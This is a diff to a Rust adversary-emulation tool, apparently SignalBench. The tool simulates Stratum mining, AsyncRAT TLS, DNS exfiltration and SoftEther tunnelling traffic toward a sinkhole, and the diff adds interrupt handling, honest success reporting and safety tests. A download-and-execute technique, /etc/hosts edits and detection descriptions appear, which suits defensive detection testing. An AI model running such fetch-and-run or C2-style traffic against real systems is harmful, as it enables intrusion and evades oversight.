@@ -5826,6 +5972,12 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                 };
 
                 for &port in STRATUM_PORTS {
+                    // Each session dwells 5 s: a signal, or the hive's
+                    // abort, ends the run after the one in progress.
+                    if crate::runner::interrupt::interrupted() || run_record::told_to_stop() {
+                        writeln!(log, "{domain}:{port}: not started (interrupted)").unwrap();
+                        continue;
+                    }
                     stratum_attempts += 1;
                     let addr = format!("{}:{}", connect_host, port);
                     let display = format!("{}:{}", domain, port);
@@ -6009,7 +6161,7 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                                     job_id = format!("sb{:02}", round + 2);
                                 }
                                 if round < 3 {
-                                    sleep(Duration::from_millis(1000)).await;
+                                    crate::runner::interrupt::sleep_unless_interrupted(Duration::from_millis(1000)).await;
                                 }
                             }
 
@@ -6048,10 +6200,7 @@ impl AttackTechnique for SuspiciousDomainsStratum {
                             if elapsed < std::time::Duration::from_secs(5) {
                                 let top_up =
                                     std::time::Duration::from_secs(5) - elapsed;
-                                sleep(Duration::from_millis(
-                                    top_up.as_millis() as u64,
-                                ))
-                                .await;
+                                crate::runner::interrupt::sleep_unless_interrupted(top_up).await;
                             }
                             writeln!(
                                 log,
@@ -6093,14 +6242,12 @@ impl AttackTechnique for SuspiciousDomainsStratum {
             )
             .unwrap();
 
-            let mut artifacts = vec![log_file.clone()];
-            if hosts_modified {
-                artifacts.push(HOSTS_ARTIFACT_MARKER.to_string());
-            }
+            let mut artifacts = run.finish();
+            hosts_block.keep_for_cleanup(&mut artifacts);
 
             Ok(SimulationResult {
                 technique_id: "T1071-IOC-STRATUM".to_string(),
-                success: true,
+                success: stratum_connected > 0 || stratum_attempts == 0,
                 message: format!(
                     "Stratum v1 mining simulation: {} TCP attempts ({} connected) across \
                      {} hosts x {} ports",
@@ -6116,42 +6263,7 @@ impl AttackTechnique for SuspiciousDomainsStratum {
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            debug!("[T1071-IOC-STRATUM] Starting cleanup");
-            if artifacts.contains(&HOSTS_ARTIFACT_MARKER.to_string()) {
-                if is_running_as_root() {
-                    match remove_hosts_entries() {
-                        Ok(()) => {
-                            info!("[T1071-IOC-STRATUM] Cleaned up /etc/hosts entries");
-                        }
-                        Err(e) => {
-                            warn!(
-                                "[T1071-IOC-STRATUM] Failed to clean up /etc/hosts: {}",
-                                e
-                            );
-                        }
-                    }
-                } else {
-                    warn!(
-                        "[T1071-IOC-STRATUM] Cannot clean up /etc/hosts without root"
-                    );
-                }
-            }
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!(
-                            "[T1071-IOC-STRATUM] Failed to remove {}: {}",
-                            artifact, e
-                        );
-                    } else {
-                        debug!("[T1071-IOC-STRATUM] Removed: {}", artifact);
-                    }
-                }
-            }
-            info!("[T1071-IOC-STRATUM] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { clean_up_domains("T1071-IOC-STRATUM", artifacts) })
     }
 }
 
@@ -6167,7 +6279,7 @@ impl AttackTechnique for SuspiciousDomainsAsyncRat {
             description: "Initiates a TLS 1.2 handshake to sinkhole:8888 via openssl s_client. \
                 The sinkhole presents a self-signed certificate with CN=AsyncRAT Server. \
                 TLS 1.2 is required: in TLS 1.3 the Certificate message is encrypted, making \
-                the CN= IOC invisible to PA-440 inline inspection without full SSL decryption. \
+                the CN= IOC invisible to inline inspection without full TLS decryption. \
                 -tls1_2 forces the older record format so the Certificate appears in plaintext \
                 on the wire. SNI is set to asyncrat.signalbench.local."
                 .to_string(),
@@ -6194,16 +6306,14 @@ impl AttackTechnique for SuspiciousDomainsAsyncRat {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1071_asyncrat.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_t1071_asyncrat.log";
+            let requested_log = param(config, "log_file");
             let timeout = config
                 .parameters
                 .get("timeout")
@@ -6224,15 +6334,15 @@ impl AttackTechnique for SuspiciousDomainsAsyncRat {
                         "DRY RUN: Would send TLS 1.2 handshake to {}:8888 (CN=AsyncRAT Server)",
                         sinkhole_ip
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             let sinkhole_ip = resolve_sinkhole_ip().await;
 
-            let mut log = File::create(&log_file)
-                .map_err(|e| format!("Failed to create log file: {}", e))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
             writeln!(
                 log,
                 "# SignalBench T1071-IOC-ASYNCRAT - AsyncRAT TLS Certificate Simulation"
@@ -6250,7 +6360,7 @@ impl AttackTechnique for SuspiciousDomainsAsyncRat {
             writeln!(log, "SNI: asyncrat.signalbench.local").unwrap();
             print!("  {:<48} ", asyncrat_addr);
 
-            match async_timeout(
+            let ended = async_timeout(
                 Duration::from_secs(u64::from(timeout) + 2),
                 Command::new("openssl")
                     .args([
@@ -6265,101 +6375,40 @@ impl AttackTechnique for SuspiciousDomainsAsyncRat {
                     .stdin(Stdio::null())
                     .output(),
             )
-            .await
-            {
-                Ok(Ok(output)) => {
-                    let stdout = String::from_utf8_lossy(&output.stdout);
-                    let ec = output.status.code().unwrap_or(-1);
-                    let cert_line = stdout
-                        .lines()
-                        .find(|l| {
-                            l.contains("subject")
-                                || l.contains("CN=")
-                                || l.contains("issuer")
-                        })
-                        .unwrap_or("(no cert info)");
-                    if ec == 0 || stdout.contains("CONNECTION ESTABLISHED") {
-                        println!("CONNECTED");
-                        writeln!(
-                            log,
-                            "AsyncRAT TLS: CONNECTED ({})",
-                            cert_line.trim()
-                        )
-                        .unwrap();
-                        info!(
-                            "[T1071-IOC-ASYNCRAT] TLS connected to {}: {}",
-                            asyncrat_addr,
-                            cert_line.trim()
-                        );
-                    } else {
-                        println!("ATTEMPTED (ec={})", ec);
-                        writeln!(
-                            log,
-                            "AsyncRAT TLS: ATTEMPTED (ec={}, {})",
-                            ec,
-                            cert_line.trim()
-                        )
-                        .unwrap();
-                        info!(
-                            "[T1071-IOC-ASYNCRAT] TLS attempted {}: ec={}",
-                            asyncrat_addr, ec
-                        );
-                    }
+            .await;
+            let handshake = handshake(ended);
+            match &handshake {
+                Handshake::Completed(certificate) => {
+                    println!("CONNECTED");
+                    writeln!(log, "AsyncRAT TLS: CONNECTED ({certificate})").unwrap();
+                    info!("[T1071-IOC-ASYNCRAT] TLS connected to {asyncrat_addr}: {certificate}");
                 }
-                Ok(Err(e)) => {
-                    println!("ERROR ({})", e);
-                    writeln!(log, "AsyncRAT TLS: ERROR ({})", e).unwrap();
-                    debug!(
-                        "[T1071-IOC-ASYNCRAT] TLS error at {}: {} (openssl not installed?)",
-                        asyncrat_addr, e
-                    );
+                Handshake::NotCompleted(why) => {
+                    println!("ATTEMPTED ({why})");
+                    writeln!(log, "AsyncRAT TLS: ATTEMPTED ({why})").unwrap();
+                    info!("[T1071-IOC-ASYNCRAT] TLS attempted {asyncrat_addr}: {why}");
                 }
-                Err(_) => {
-                    println!("TIMEOUT");
-                    writeln!(log, "AsyncRAT TLS: TIMEOUT").unwrap();
-                    debug!(
-                        "[T1071-IOC-ASYNCRAT] TLS timeout at {}",
-                        asyncrat_addr
-                    );
+                Handshake::NotRun(why) => {
+                    println!("ERROR ({why})");
+                    writeln!(log, "AsyncRAT TLS: ERROR ({why})").unwrap();
+                    warn!("[T1071-IOC-ASYNCRAT] openssl not run: {why}");
                 }
             }
             println!("{}", "-".repeat(60));
-            info!(
-                "[T1071-IOC-ASYNCRAT] Complete: TLS 1.2 handshake to {}",
-                asyncrat_addr
-            );
 
+            let (success, message) = asyncrat_outcome(&handshake, &asyncrat_addr);
             Ok(SimulationResult {
                 technique_id: "T1071-IOC-ASYNCRAT".to_string(),
-                success: true,
-                message: format!(
-                    "AsyncRAT TLS 1.2 handshake to {} (CN=AsyncRAT Server, \
-                     SNI=asyncrat.signalbench.local)",
-                    asyncrat_addr
-                ),
-                artifacts: vec![log_file],
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!(
-                            "[T1071-IOC-ASYNCRAT] Failed to remove {}: {}",
-                            artifact, e
-                        );
-                    } else {
-                        debug!("[T1071-IOC-ASYNCRAT] Removed: {}", artifact);
-                    }
-                }
-            }
-            info!("[T1071-IOC-ASYNCRAT] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { clean_up_domains("T1071-IOC-ASYNCRAT", artifacts) })
     }
 }
 
@@ -6397,16 +6446,14 @@ impl AttackTechnique for SuspiciousDomainsDns {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1071_dns.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_t1071_dns.log";
+            let requested_log = param(config, "log_file");
 
             if dry_run {
                 let sinkhole_ip = resolve_sinkhole_ip().await;
@@ -6423,15 +6470,15 @@ impl AttackTechnique for SuspiciousDomainsDns {
                          to {}:53",
                         sinkhole_ip
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             let sinkhole_ip = resolve_sinkhole_ip().await;
 
-            let mut log = File::create(&log_file)
-                .map_err(|e| format!("Failed to create log file: {}", e))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
             writeln!(
                 log,
                 "# SignalBench T1071-IOC-DNS - Malware DNS Probe Simulation"
@@ -6590,35 +6637,20 @@ impl AttackTechnique for SuspiciousDomainsDns {
 
             Ok(SimulationResult {
                 technique_id: "T1071-IOC-DNS".to_string(),
-                success: true,
+                success: dns_sent > 0,
                 message: format!(
                     "DNS probe simulation: {} packets sent to {}:53 \
                      (dnscat2 + CS A/TXT + T1048 exfil burst)",
                     dns_sent, sinkhole_ip
                 ),
-                artifacts: vec![log_file],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!(
-                            "[T1071-IOC-DNS] Failed to remove {}: {}",
-                            artifact, e
-                        );
-                    } else {
-                        debug!("[T1071-IOC-DNS] Removed: {}", artifact);
-                    }
-                }
-            }
-            info!("[T1071-IOC-DNS] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { clean_up_domains("T1071-IOC-DNS", artifacts) })
     }
 }
 
@@ -6628,7 +6660,7 @@ impl AttackTechnique for SuspiciousDomainsDns {
 //
 // SoftEther VPN (originally PacketiX VPN) uses an HTTP-mode transport:
 // binary PACK-serialised messages are exchanged as HTTPS POST bodies to
-// /vpnsvc/connect.cgi on port 992.  PA-440 App-ID classifies the
+// /vpnsvc/connect.cgi on port 992.  Palo Alto App-ID classifies the
 // bidirectional TLS + HTTP-PACK flow as "softether-vpn" / "PacketiX VPN"
 // (both labels appear in Palo Alto's App-ID database for the same protocol).
 //
@@ -6698,7 +6730,7 @@ const SE_SESSIONS: u32 = 3; // sessions per run (3 × 3 = 9 requests ≈ SharePo
 async fn softether_vpn_session(
     client: &reqwest::Client,
     session_num: u32,
-    log: &mut File,
+    log: &mut RunLog,
     timeout_secs: u32,
 ) -> u32 {
     let client_id: u32 = rand::random();
@@ -6797,8 +6829,8 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
                  {SE_PORT}, each comprising a three-round binary PACK handshake (hello → login → \
                  getconfig) against the sinkhole at {SE_HOST}:{SE_PORT}. \
                  Total: {} HTTPS POST requests (~{}x SharePoint exfil volume). \
-                 PA-440 App-ID classifies the bidirectional TLS + HTTP-PACK flow as \
-                 'softether-vpn' / 'PacketiX VPN'. MITRE T1572 — Protocol Tunneling. \
+                 A firewall that identifies applications can classify the bidirectional TLS + HTTP-PACK flow \
+                 as 'softether-vpn' / 'PacketiX VPN'. MITRE T1572 — Protocol Tunneling. \
                  Reference: Unit42 CL-STA-1062 / TinyRCT backdoor; \
                  SoftEther src/Cedar/Http.c + src/Mayaqua/Pack.c.",
                 SE_SESSIONS * 3,
@@ -6820,7 +6852,7 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
                 },
             ],
             detection: format!(
-                "PA-440 App-ID: 'softether-vpn' / 'PacketiX VPN' on port {SE_PORT}. \
+                "Palo Alto App-ID: 'softether-vpn' / 'PacketiX VPN' on port {SE_PORT}. \
                  IDS: HTTPS POST to /vpnsvc/connect.cgi with 4-byte BE element-count prefix \
                  in the body (SoftEther PACK format). \
                  Behavioural: repeated HTTPS connections to port {SE_PORT} from a non-VPN process."
@@ -6829,16 +6861,14 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1572_softether.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_t1572_softether.log";
+            let requested_log = param(config, "log_file");
             let timeout = config
                 .parameters
                 .get("timeout")
@@ -6861,7 +6891,7 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
                          ({SE_SESSIONS} SoftEther sessions, sinkhole {sinkhole_ip})",
                         SE_SESSIONS * 3
                     ),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
@@ -6871,15 +6901,11 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
                     format!("Failed to parse sinkhole address {sinkhole_ip}:{SE_PORT}: {e}")
                 })?;
 
-            let client = reqwest::Client::builder()
-                .danger_accept_invalid_certs(true)
-                .resolve(SE_HOST, sinkhole_addr)
-                .timeout(Duration::from_secs(u64::from(timeout) + 2))
-                .build()
-                .map_err(|e| format!("Failed to build HTTP client: {e}"))?;
+            let client =
+                sinkhole_client(&[SE_HOST], sinkhole_addr, Duration::from_secs(u64::from(timeout) + 2))?;
 
-            let mut log = File::create(&log_file)
-                .map_err(|e| format!("Failed to create log file: {e}"))?;
+            let mut run = RunFiles::new();
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
             writeln!(log, "# SignalBench T1572-SOFTETHER - SoftEther VPN Protocol Tunneling").unwrap();
             writeln!(log, "# Timestamp: {}", chrono::Local::now()).unwrap();
             writeln!(log, "# Sinkhole:  {sinkhole_ip} (resolved from sinkhole.signalbench.sigre.xyz)").unwrap();
@@ -6922,33 +6948,424 @@ impl AttackTechnique for SuspiciousDomainsSoftEther {
                 SE_SESSIONS * 3
             );
 
-            Ok(SimulationResult {
-                technique_id: "T1572-SOFTETHER".to_string(),
-                success: true,
-                message: format!(
+            let (success, message) = requests_outcome(
+                total_ok,
+                SE_SESSIONS * 3,
+                format!(
                     "SoftEther VPN simulation: {total_ok}/{} HTTPS POSTs to \
                      https://{SE_HOST}:{SE_PORT}{SE_PATH} (sinkhole {sinkhole_ip})",
                     SE_SESSIONS * 3
                 ),
-                artifacts: vec![log_file],
+            );
+            Ok(SimulationResult {
+                technique_id: "T1572-SOFTETHER".to_string(),
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = fs::remove_file(artifact) {
-                        warn!("[T1572-SOFTETHER] Failed to remove {artifact}: {e}");
-                    } else {
-                        debug!("[T1572-SOFTETHER] Removed: {artifact}");
-                    }
-                }
-            }
-            info!("[T1572-SOFTETHER] Cleanup complete");
-            Ok(())
-        })
+        Box::pin(async move { remove_artifacts(artifacts) })
+    }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+
+    /// val110 net-07: "File downloaded to ..." with no file.
+    #[test]
+    fn a_failed_download_is_not_reported_as_downloaded() {
+        let (ok, m) = ingress_transfer_outcome(&Err("curl exit 6: Could not resolve host".into()), "https://x/elf", "/tmp/f", "/tmp/l");
+        assert!(!ok && !m.contains("File downloaded"), "{m}");
+        let (ok, m) = ingress_transfer_outcome(&Ok(()), "https://x/elf", "/tmp/f", "/tmp/l");
+        assert!(ok && m.contains("File downloaded to /tmp/f"));
+        // and T1105.001, T1567.002-SP and T1572-SOFTETHER: no answer at all
+        // is no success, some are partial
+        let (ok, m) = github_outcome(0, 5, "curl: No such file or directory");
+        assert!(!ok && m.contains("0 of 5") && m.contains("No such file"), "{m}");
+        let (ok, m) = github_outcome(3, 5, "curl exit 28");
+        assert!(ok && m.starts_with("[PARTIAL] 3 of 5"), "{m}");
+        assert_eq!(github_outcome(5, 5, ""), (true, "Successfully attempted 5 suspicious GitHub downloads".into()));
+        assert_eq!(requests_outcome(9, 9, "9/9".into()), (true, "9/9".into()));
+        assert_eq!(requests_outcome(8, 9, "8/9".into()), (true, "[PARTIAL] 8/9".into()));
+        assert_eq!(requests_outcome(0, 9, "0/9".into()), (false, "0/9".into()));
+        let info = IngressToolTransfer {}.info();
+        let p = info.parameters.iter().find(|p| p.name == "output_file").unwrap();
+        assert_eq!(p.default.as_deref(), Some("/tmp/signalbench_malware_test"));
+    }
+}
+
+#[cfg(test)]
+mod handshake_tests {
+    use super::*;
+
+    /// T1071-IOC-ASYNCRAT said "AsyncRAT TLS 1.2 handshake to ..." with no
+    /// openssl on the host, or a port that refused.
+    #[tokio::test]
+    async fn only_a_completed_handshake_is_called_one() {
+        let ended = |program: &'static str, script: &'static str| async move {
+            let run = Command::new(program).args(["-c", script]).output().await;
+            asyncrat_outcome(&handshake(Ok(run)), "192.0.2.9:8888")
+        };
+        let (_, m) = ended("signalbench-no-such-openssl", "").await;
+        assert!(m.starts_with("[UNAVAILABLE]") && m.contains("nothing was sent"), "{m}");
+        let (ok, m) = ended("sh", "echo 'connect:errno=111' >&2; exit 1").await;
+        assert!(ok && m.starts_with("[PARTIAL]") && m.contains("openssl exit 1: connect:errno=111"), "{m}");
+        let late = async_timeout(Duration::from_millis(1), std::future::pending()).await;
+        let (_, m) = asyncrat_outcome(&handshake(late), "192.0.2.9:8888");
+        assert!(m.starts_with("[PARTIAL]") && m.contains("no answer in time"), "{m}");
+        let script = "printf 'CONNECTION ESTABLISHED\nPeer certificate: CN = AsyncRAT Server\n' >&2";
+        let (ok, m) = ended("sh", script).await;
+        assert!(ok && m.starts_with("AsyncRAT TLS 1.2 handshake to 192.0.2.9:8888 (CN="), "{m}");
+        let run = Command::new("sh").args(["-c", script]).output().await;
+        assert_eq!(handshake(Ok(run)), Handshake::Completed("Peer certificate: CN = AsyncRAT Server".into()));
+    }
+}
+
+#[cfg(test)]
+mod safety_tests {
+    use super::*;
+    use std::os::unix::fs::PermissionsExt;
+
+    fn config(pairs: &[(&str, &str)]) -> TechniqueConfig {
+        let mut c = TechniqueConfig::default();
+        for (k, v) in pairs {
+            c.parameters.insert(k.to_string(), v.to_string());
+        }
+        c
+    }
+
+    /// rc safety S1: root made /tmp/signalbench_malware_test executable and
+    /// ran it whether or not its own download had worked: a script another
+    /// user had put there ran as root.
+    #[tokio::test]
+    async fn only_what_this_run_downloaded_is_executed() {
+        let temp = tempfile::tempdir().unwrap();
+        let ran = temp.path().join("ran");
+        let planted = temp.path().join("signalbench_malware_test");
+        let evil = format!("#!/bin/sh\necho planted >> {}\n", ran.display());
+        std::fs::write(&planted, &evil).unwrap();
+        std::fs::set_permissions(&planted, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let log = temp.path().join("t1105.log");
+        let log = log.to_str().unwrap();
+        let t = IngressToolTransfer {};
+        let missing = "file:///nonexistent/signalbench/elf";
+        // the planted file named: refused, and it neither runs nor changes
+        let c = config(&[("url", missing), ("output_file", planted.to_str().unwrap()), ("log_file", log)]);
+        let e = t.execute(&c, false).await.unwrap_err();
+        assert!(e.contains("refused"), "{e}");
+        assert!(!ran.exists());
+        assert_eq!(std::fs::read_to_string(&planted).unwrap(), evil);
+        // the default: a failed download is not executed
+        let r = t.execute(&config(&[("url", missing), ("log_file", log)]), false).await.unwrap();
+        assert!(!r.success);
+        let text = std::fs::read_to_string(log).unwrap();
+        assert!(text.contains("Not executed: the download failed"), "{text}");
+        t.cleanup(&r.artifacts).await.unwrap();
+        // a good one is, from a private directory
+        let good = temp.path().join("good");
+        std::fs::write(&good, format!("#!/bin/sh\necho \"$0\" >> {}\n", ran.display())).unwrap();
+        let url = format!("file://{}", good.display());
+        let r = t.execute(&config(&[("url", &url), ("log_file", log)]), false).await.unwrap();
+        assert!(r.success, "{}", r.message);
+        let program = std::fs::read_to_string(&ran).unwrap();
+        assert!(program.starts_with("/tmp/signalbench_malware_test_"), "{program}");
+        assert!(program.trim().ends_with("/signalbench_malware_test"), "{program}");
+        let dir = Path::new(program.trim()).parent().unwrap();
+        assert_eq!(std::fs::metadata(dir).unwrap().permissions().mode() & 0o777, 0o700);
+        t.cleanup(&r.artifacts).await.unwrap();
+        assert!(!dir.exists());
+    }
+
+    /// The hosts block goes in and comes out with the file's own mode kept
+    /// (whatever the umask), and no marker file in /tmp says whether to.
+    #[test]
+    fn the_hosts_block_is_added_and_removed_whole() {
+        let temp = tempfile::tempdir().unwrap();
+        let hosts = temp.path().join("hosts");
+        let original = "127.0.0.1 localhost\n10.0.0.5 db\n";
+        std::fs::write(&hosts, original).unwrap();
+        std::fs::set_permissions(&hosts, std::fs::Permissions::from_mode(0o644)).unwrap();
+        assert!(add_hosts_block(&hosts, "192.0.2.9").unwrap());
+        assert!(!add_hosts_block(&hosts, "192.0.2.9").unwrap(), "added once");
+        let text = std::fs::read_to_string(&hosts).unwrap();
+        assert!(text.contains("192.0.2.9    signalbench-rat.xyz") && text.starts_with(original), "{text}");
+        let mode = || std::fs::metadata(&hosts).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode(), 0o644, "every user reads /etc/hosts");
+        remove_hosts_block(&hosts).unwrap();
+        assert_eq!(std::fs::read_to_string(&hosts).unwrap(), original);
+        assert_eq!(mode(), 0o644);
+        assert_eq!(std::fs::read_dir(temp.path()).unwrap().count(), 1, "no temporary file left");
+        // half a block: said, not guessed at
+        std::fs::write(&hosts, format!("{original}{HOSTS_MARKER_START}\n1.2.3.4 x\n")).unwrap();
+        assert!(remove_hosts_block(&hosts).unwrap_err().contains("manual cleanup"));
+        assert!(!HOSTS_ARTIFACT_MARKER.starts_with("/tmp"));
+    }
+
+    /// What was there comes back exactly, a link stays a link, and the
+    /// SELinux label and ACL -- extended attributes, as the one here -- stay
+    /// with the file.
+    #[test]
+    fn etc_hosts_comes_back_as_it_was() {
+        use std::os::unix::fs::MetadataExt;
+        let c = |text: &str| std::ffi::CString::new(text).unwrap();
+        let label = |p: &Path| {
+            let mut value = [0u8; 16];
+            let (path, name) = (c(p.to_str().unwrap()), c("user.signalbench"));
+            let n = unsafe { libc::getxattr(path.as_ptr(), name.as_ptr(), value.as_mut_ptr().cast(), value.len()) };
+            usize::try_from(n).ok().map(|n| value[..n].to_vec())
+        };
+        let temp = tempfile::tempdir_in("/var/tmp").unwrap();
+        let hosts = temp.path().join("managed_hosts");
+        for original in ["127.0.0.1 localhost\n\n\n", "", "\n::1 ip6\n"] {
+            std::fs::write(&hosts, original).unwrap();
+            let (path, name) = (c(hosts.to_str().unwrap()), c("user.signalbench"));
+            unsafe { libc::setxattr(path.as_ptr(), name.as_ptr(), c"net_conf_t".as_ptr().cast(), 10, 0) };
+            let labelled = label(&hosts);
+            let link = temp.path().join("hosts");
+            let _ = std::fs::remove_file(&link);
+            std::os::unix::fs::symlink(&hosts, &link).unwrap();
+            let inode = std::fs::metadata(&hosts).unwrap().ino();
+            assert!(add_hosts_block(&link, "192.0.2.9").unwrap());
+            assert_ne!(std::fs::metadata(&hosts).unwrap().ino(), inode, "replaced in one rename");
+            assert_eq!(label(&hosts), labelled);
+            assert!(std::fs::read_to_string(&hosts).unwrap().contains("192.0.2.9    signalbench-rat.xyz"));
+            remove_hosts_block(&link).unwrap();
+            assert!(std::fs::symlink_metadata(&link).unwrap().is_symlink());
+            assert_eq!(std::fs::read_to_string(&hosts).unwrap(), original);
+            assert_eq!(label(&hosts), labelled);
+        }
+        // one that leads to a file another user can change is not followed
+        std::fs::write(&hosts, "").unwrap();
+        std::fs::set_permissions(&hosts, std::fs::Permissions::from_mode(0o666)).unwrap();
+        assert!(add_hosts_block(&temp.path().join("hosts"), "192.0.2.9").is_err());
+    }
+
+    /// The block is in the run's record before it is in the file: after the
+    /// signal handler gives up waiting, cleanup is given what that names.
+    /// One that was there already is another run's.
+    #[tokio::test]
+    async fn the_hosts_block_is_in_the_runs_record() {
+        let temp = tempfile::tempdir().unwrap();
+        let hosts = temp.path().join("hosts");
+        std::fs::write(&hosts, "127.0.0.1 localhost\n").unwrap();
+        for ours in [true, false] {
+            let record = std::sync::Arc::new(run_record::RunRecord::default());
+            let added = run_record::scope(record.clone(), async { add_hosts_block(&hosts, "192.0.2.9") }).await;
+            assert_eq!(added, Ok(ours));
+            let named = record.outstanding("").artifacts.contains(&HOSTS_ARTIFACT_MARKER.to_string());
+            assert_eq!(named, ours);
+        }
+    }
+
+    /// T1071-IOC-HTTP, T1071-IOC-STRATUM and a malware check-in item, which
+    /// connect to nothing now.
+    async fn the_domain_loops_go_nowhere(dir: &Path) {
+        let http = dir.join("http.log");
+        let c = config(&[("log_file", http.to_str().unwrap())]);
+        let r = SuspiciousDomainsHttp {}.execute(&c, false).await.unwrap();
+        assert!(r.message.contains(": 0 domain connections"), "{}", r.message);
+        let text = std::fs::read_to_string(&http).unwrap();
+        assert_eq!(text.matches("not tested (interrupted)").count(), 20, "{text}");
+        let stratum = dir.join("stratum.log");
+        let c = config(&[("log_file", stratum.to_str().unwrap())]);
+        let r = SuspiciousDomainsStratum {}.execute(&c, false).await.unwrap();
+        assert!(r.message.contains(": 0 TCP attempts"), "{}", r.message);
+        let text = std::fs::read_to_string(&stratum).unwrap();
+        assert_eq!(text.matches("not started (interrupted)").count(), 4, "{text}");
+        use crate::techniques::malware_check_ins::{run, BLACKENERGY};
+        let check_ins = dir.join("check_ins.log");
+        let c = config(&[("log_file", check_ins.to_str().unwrap())]);
+        // execute would look the sinkhole up first, which no test's can
+        let r = run(&BLACKENERGY, &c, "127.0.0.1:80".parse().unwrap()).await.unwrap();
+        assert!(!r.success && r.message.contains(": 0 of 6 answered; with published names 0 of 6"), "{}", r.message);
+        let text = std::fs::read_to_string(&check_ins).unwrap();
+        let sent = text.split("=== Summary").next().unwrap();
+        assert_eq!(sent.matches(": not sent (interrupted)").count(), 12, "{text}");
+        assert!(!sent.contains("Check request"), "{text}");
+    }
+
+    /// Told to stop, neither goes through more domains (each may take a name
+    /// lookup's 20 s or a session's 5 s, and the handler waits 120 s for the
+    /// run).
+    #[tokio::test]
+    async fn the_domain_loop_ends_when_told_to_stop() {
+        if is_running_as_root() {
+            return; // it would write /etc/hosts
+        }
+        let temp = tempfile::tempdir().unwrap();
+        let record = std::sync::Arc::new(run_record::RunRecord::default());
+        record.stop("Aborted by server request");
+        run_record::scope(record, the_domain_loops_go_nowhere(temp.path())).await;
+    }
+
+    const SIGNALLED_DIR: &str = "SIGNALBENCH_DOMAIN_LOOP_TEST_DIR";
+
+    /// The child of the test below: a signal is the whole process's.
+    #[tokio::test]
+    #[ignore = "started by the test below in a child process"]
+    async fn signalled_child() {
+        let Ok(dir) = std::env::var(SIGNALLED_DIR) else {
+            return;
+        };
+        // what the signal's handler does, with no run to wait for
+        crate::runner::interrupt::on_signal(Duration::ZERO).await;
+        the_domain_loops_go_nowhere(Path::new(&dir)).await;
+        println!("PROBE went nowhere");
+    }
+
+    /// v1.10 rc 2, TG-6: the same after a Ctrl-C.
+    #[test]
+    fn the_domain_loops_end_after_a_signal() {
+        if is_running_as_root() {
+            return; // they would write /etc/hosts
+        }
+        let temp = tempfile::tempdir().unwrap();
+        let out = crate::utils::subprocess::StdCommand::new(std::env::current_exe().unwrap())
+            .args(["--exact", "techniques::command_and_control::safety_tests::signalled_child", "--ignored", "--nocapture"])
+            .env(SIGNALLED_DIR, temp.path())
+            .output()
+            .unwrap();
+        let text = String::from_utf8_lossy(&out.stdout);
+        assert!(
+            out.status.success() && text.contains("PROBE went nowhere"),
+            "{text}\n{}",
+            String::from_utf8_lossy(&out.stderr)
+        );
+    }
+
